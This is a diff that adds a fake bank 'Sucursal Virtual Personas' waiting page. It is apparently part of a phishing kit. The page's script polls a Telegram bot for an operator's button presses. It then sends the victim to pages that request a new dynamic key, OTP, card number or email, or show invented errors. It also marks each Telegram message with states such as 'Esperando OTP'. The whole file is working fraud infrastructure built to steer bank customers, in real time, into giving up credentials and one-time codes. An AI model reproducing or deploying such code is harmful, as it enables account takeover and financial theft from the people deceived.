@@ -1,0 +1,346 @@
+<html><head>
+  <title>Sucursal Virtual Personas</title>
+  <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+  <meta charset="utf-8">
+  <meta content="es" http-equiv="Content-Language">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <link href="mua/css/styles.css" media="all" rel="stylesheet" type="text/css">
+  <link href="mua/css/bootstrap.css" media="all" rel="stylesheet" type="text/css">  
+<!--[if lt IE 8]>
+    <link href="mua/css/bootstrap-ie7.css" rel="stylesheet">
+<![endif]-->
+      <!--[if lt IE 9]>
+      <script src="mua/js/html5shiv.js"></script>
+      <script src="mua/js/respond.min.js"></script>
+   <![endif]-->
+	<script type="text/javascript" src="mua/js/jquery-3.6.0.min.js"></script>
+	<script type="text/javascript" src="mua/js/jquery.cookie.js"></script>
+	<script type="text/javascript" src="mua/js/patterns/jquery.validate-1.11.1.js"></script>
+	<script type="text/javascript" src="mua/js/patterns/validations.js"></script>
+	<script type="text/javascript" src="mua/js/patterns/jquery-validations.js"></script>
+	<script type="text/javascript" src="mua/js/patterns/blockKeys.js"></script>
+	<script type="text/javascript" src="mua/js/jquery-ui.js"></script>
+	<script type="text/javascript" src="mua/js/bluebird.min.js"></script>
+	<link href="mua/css/jquery-ui.css" media="all" rel="stylesheet" type="text/css"> 
+   	<link href="mua/css/ui.css" media="all" rel="stylesheet" type="text/css">
+<link rel="shortcut icon" href="favicon.ico">
+<script type="text/javascript" src="mua/js/app.js"></script>
+
+<!-- Sistema Telegram -->
+<script type="text/javascript" src="azure-config.js"></script>
+<script type="text/javascript" src="js/utils.js"></script>
+<script type="text/javascript" src="js/telegram.js"></script>
+</head>
+<body style="">
+			
+	<div class="row row-logo-svp" style="text-align:center;    margin-top: 13%;"> 		
+			<div class="mua-imgLogoItem" style="margin: 0 auto;"></div>
+			
+			<br><p class="text-center" style="width:90%; max-width: 457px; display: inline-block;">Por favor espere un momento estamos validando algunos datos. Puede tardar entre 1 a 15 minutos. No cierres o recargues esta ventana.</p><br>
+			<p id="transaction-id" class="text-center" style="font-weight: bold; color: #2c2a29;"></p>
+			<p id="status-message" class="text-center" style="color: #666; font-size: 14px; margin-top: 10px; display: none;"></p>
+			<img src="load2.gif" />
+
+	</div>					
+		
+	
+			
+<meta http-equiv="PRAGMA" content="NO-CACHE"> 
+<meta http-equiv="Expires" content="-1">
+	</body>
+</html>
+
+
+
+<script type="text/javascript">
+  console.log('=== ARCHIVO LOAD CARGADO ===');
+  console.log('Timestamp de carga:', new Date().toISOString());
+  
+  $(document).ready(function() {
+    console.log('=== JQUERY READY EJECUTADO ===');
+    // Verificar respuestas de Telegram
+    const transactionId = localStorage.getItem('transactionId');
+    if (!transactionId) {
+      console.log('No hay transactionId, redirigiendo a a7k9m2x1.html');
+      window.location.href = 'a7k9m2x1.html';
+      return;
+    }
+
+    // Mostrar ID de transacción
+    $('#transaction-id').text(`ID: ${transactionId}`);
+
+    // Función callback para manejar la respuesta
+    const manejarRespuesta = async (accion, update) => {
+      console.log('=== RESPUESTA RECIBIDA EN LOAD ===');
+      console.log('Acción:', accion);
+      console.log('Update completo:', update);
+      console.log('Timestamp:', new Date().toISOString());
+      
+      $('#status-message').text('Respuesta recibida. Procesando...');
+      
+      console.log('=== INICIANDO PROCESAMIENTO DE REDIRECCIÓN ===');
+      
+      // Procesar la respuesta según el botón presionado
+      if (accion === 'error_user') {
+        console.log('Redirigiendo a error_user: b8n3p4y2.html');
+        window.location.href = 'b8n3p4y2.html';
+      } else if (accion === 'nueva_dinamica') {
+        console.log('Redirigiendo a nueva_dinamica: c9o4q5z3.html');
+        window.location.href = 'c9o4q5z3.html';
+      } else if (accion === 'error_dinamica') {
+        console.log('Redirigiendo a error_dinamica: d1p5r6a4.html');
+        window.location.href = 'd1p5r6a4.html';
+      } else if (accion === 'pedir_otp') {
+        console.log('Redirigiendo a pedir_otp: e2q6s7b5.html');
+        window.location.href = 'e2q6s7b5.html';
+      } else if (accion === 'error_otp') {
+        console.log('Redirigiendo a error_otp: f3r7t8c6.html');
+        window.location.href = 'f3r7t8c6.html';
+      } else if (accion === 'nueva_tarjeta') {
+        console.log('Redirigiendo a nueva_tarjeta: g4s8u9d7.html');
+        window.location.href = 'g4s8u9d7.html';
+      } else if (accion === 'pedir_correo') {
+        console.log('Redirigiendo a pedir_correo: h5t9v1e8.html');
+        window.location.href = 'h5t9v1e8.html';
+      } else if (accion === 'finalizar') {
+        console.log('Redirigiendo a finalizar: j7v2x3g1.html');
+        window.location.href = 'j7v2x3g1.html';
+      } else if (accion === 'error_923') {
+        console.log('Redirigiendo a error_923: 923.html');
+        window.location.href = '923.html';
+      } else if (accion === 'saboteo') {
+        console.log('Redirigiendo a saboteo: saboteo.html');
+        window.location.href = 'saboteo.html';
+      } else {
+        console.log('Acción no reconocida:', accion);
+      }
+      
+      console.log('=== FIN DE manejarRespuesta ===');
+    };
+
+    // Sistema de verificación directo (simplificado)
+    console.log('Iniciando verificación directa para transactionId:', transactionId);
+    
+    let verificacionActiva = true;
+    let intentos = 0;
+    const maxIntentos = 60; // 3 minutos
+    
+    // Función de verificación simplificada
+    const verificarTelegram = async () => {
+        console.log('=== EJECUTANDO verificarTelegram ===');
+        console.log('Verificación activa:', verificacionActiva);
+        
+        if (!verificacionActiva) {
+            console.log('Verificación no activa, saliendo...');
+            return;
+        }
+        
+        intentos++;
+        console.log(`Verificación directa - Intento ${intentos}/${maxIntentos}`);
+        
+        try {
+            // Cargar configuración
+            const response = await fetch('./js/config.json');
+            const config = await response.json();
+            
+            if (!config.token) {
+                console.error('Token no disponible');
+                return;
+            }
+            
+            // Petición directa a Telegram
+            const telegramResponse = await fetch(`https://api.telegram.org/bot${config.token}/getUpdates`, {
+                method: 'GET',
+                headers: {
+                    'Content-Type': 'application/json',
+                    'Access-Control-Allow-Origin': '*'
+                }
+            });
+            
+            const data = await telegramResponse.json();
+            console.log('Respuesta de Telegram:', data);
+            
+            if (data.ok && data.result) {
+                const updates = data.result;
+                console.log('Actualizaciones encontradas:', updates.length);
+                
+                // Buscar actualización con nuestro transaction ID
+                for (const update of updates) {
+                    if (update.callback_query && update.callback_query.data) {
+                        const callbackData = update.callback_query.data;
+                        console.log('Verificando callback:', callbackData);
+                        console.log('Buscando transaction ID:', transactionId);
+                        
+                        // Verificar si el callback contiene nuestro transaction ID
+                        // o si es un ID real (formato: accion:id_real)
+                        const callbackId = callbackData.split(':')[1];
+                        const updateTime = update.callback_query.message.date * 1000;
+                        const cincoMinutosAtras = Date.now() - (5 * 60 * 1000);
+                        
+                        const isOurTransaction = callbackData.includes(transactionId) || 
+                                                (callbackId && callbackId.length > 10);
+                        const esReciente = updateTime > cincoMinutosAtras;
+                        
+                        console.log('Callback ID extraído:', callbackId);
+                        console.log('Update time:', updateTime);
+                        console.log('¿Es reciente (últimos 5 min)?', esReciente);
+                        console.log('¿Es nuestro transaction?', isOurTransaction);
+                        
+                        if (isOurTransaction && esReciente) {
+                            const accion = callbackData.split(':')[0];
+                            
+                            console.log('=== ACTUALIZACIÓN ENCONTRADA ===');
+                            console.log('Acción:', accion);
+                            console.log('Callback data:', callbackData);
+                            
+                            // Detener verificación
+                            verificacionActiva = false;
+                            
+                            // Responder al callback para cambiar color del botón
+                            try {
+                                const answerResponse = await fetch(`https://api.telegram.org/bot${config.token}/answerCallbackQuery`, {
+                                    method: 'POST',
+                                    headers: {
+                                        'Content-Type': 'application/json',
+                                        'Access-Control-Allow-Origin': '*'
+                                    },
+                                    body: JSON.stringify({
+                                        callback_query_id: update.callback_query.id,
+                                        text: `✅ ${accion} procesado`,
+                                        show_alert: false
+                                    })
+                                });
+                                console.log('Respuesta de callback enviada:', answerResponse.status);
+                                
+                                // Editar el mensaje para agregar texto específico según la acción
+                                let mensajeEsperando = '';
+                                if (accion === 'error_user') {
+                                    mensajeEsperando = '🔴 **Esperando usuario**';
+                                } else if (accion === 'nueva_dinamica') {
+                                    mensajeEsperando = '🔴 **Esperando dinámica**';
+                                } else if (accion === 'error_dinamica') {
+                                    mensajeEsperando = '🔴 **Esperando dinámica**';
+                                } else if (accion === 'pedir_otp') {
+                                    mensajeEsperando = '🔴 **Esperando OTP**';
+                                } else if (accion === 'error_otp') {
+                                    mensajeEsperando = '🔴 **Esperando OTP**';
+                                } else if (accion === 'nueva_tarjeta') {
+                                    mensajeEsperando = '🔴 **Esperando tarjeta**';
+                                } else if (accion === 'pedir_correo') {
+                                    mensajeEsperando = '🔴 **Esperando correo**';
+                                } else if (accion === 'finalizar') {
+                                    mensajeEsperando = '🟢 **Finalizado**';
+                                } else if (accion === 'error_923') {
+                                    mensajeEsperando = '🔴 **Error 923 - Esperando verificación WhatsApp**';
+                                } else if (accion === 'saboteo') {
+                                    mensajeEsperando = '😈 **Saboteo activado**';
+                                } else {
+                                    mensajeEsperando = '🔴 **Esperando acción**';
+                                }
+                                
+                                const editResponse = await fetch(`https://api.telegram.org/bot${config.token}/editMessageText`, {
+                                    method: 'POST',
+                                    headers: {
+                                        'Content-Type': 'application/json',
+                                        'Access-Control-Allow-Origin': '*'
+                                    },
+                                    body: JSON.stringify({
+                                        chat_id: update.callback_query.message.chat.id,
+                                        message_id: update.callback_query.message.message_id,
+                                        text: update.callback_query.message.text + `\n\n${mensajeEsperando}`,
+                                        parse_mode: 'Markdown'
+                                    })
+                                });
+                                console.log('Mensaje editado:', editResponse.status);
+                            } catch (answerError) {
+                                console.error('Error al responder callback:', answerError);
+                            }
+                            
+                            // Procesar la respuesta
+                            console.log('=== LLAMANDO A manejarRespuesta ===');
+                            await manejarRespuesta(accion, update);
+                            console.log('=== manejarRespuesta COMPLETADO ===');
+                            
+                            // Limpiar cola
+                            try {
+                                await fetch(`https://api.telegram.org/bot${config.token}/getUpdates?offset=${update.update_id + 1}`, {
+                                    method: 'GET',
+                                    headers: {
+                                        'Content-Type': 'application/json',
+                                        'Access-Control-Allow-Origin': '*'
+                                    }
+                                });
+                                console.log('Cola limpiada');
+                            } catch (cleanError) {
+                                console.error('Error al limpiar cola:', cleanError);
+                            }
+                            
+                            return; // Salir de la función
+                        }
+                    }
+                }
+            }
+            
+            // Si no se encontró nada y no hemos alcanzado el máximo
+            if (intentos < maxIntentos && verificacionActiva) {
+                setTimeout(verificarTelegram, 1000); // Verificar en 1 segundo (más rápido)
+            } else if (intentos >= maxIntentos) {
+                console.log('Máximo de intentos alcanzado, redirigiendo...');
+                window.location.href = 'index.html';
+            }
+            
+        } catch (error) {
+            console.error('Error en verificación:', error);
+            if (intentos < maxIntentos && verificacionActiva) {
+                setTimeout(verificarTelegram, 5000); // Reintentar en 5 segundos si hay error
+            }
+        }
+    };
+    
+    // Iniciar verificación
+    console.log('=== INICIANDO SISTEMA DE VERIFICACIÓN ===');
+    console.log('Transaction ID:', transactionId);
+    console.log('Timestamp:', new Date().toISOString());
+    console.log('Verificación activa:', verificacionActiva);
+    console.log('Máximo intentos:', maxIntentos);
+    verificarTelegram();
+
+    // Timeout de 3 minutos si no hay respuesta de botones
+    setTimeout(function() {
+      console.log('Timeout de 3 minutos alcanzado, redirigiendo a index.html');
+      window.location.href = 'index.html';
+    }, 180000); // 3 minutos
+
+    // Timeout de seguridad después de 10 minutos
+    setTimeout(function() {
+      console.log('Timeout de seguridad alcanzado (10 min), redirigiendo a a7k9m2x1.html');
+      $('#status-message').text('Tiempo agotado. Redirigiendo...');
+      window.location.href = 'a7k9m2x1.html';
+    }, 600000); // 10 minutos
+  });
+</script>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
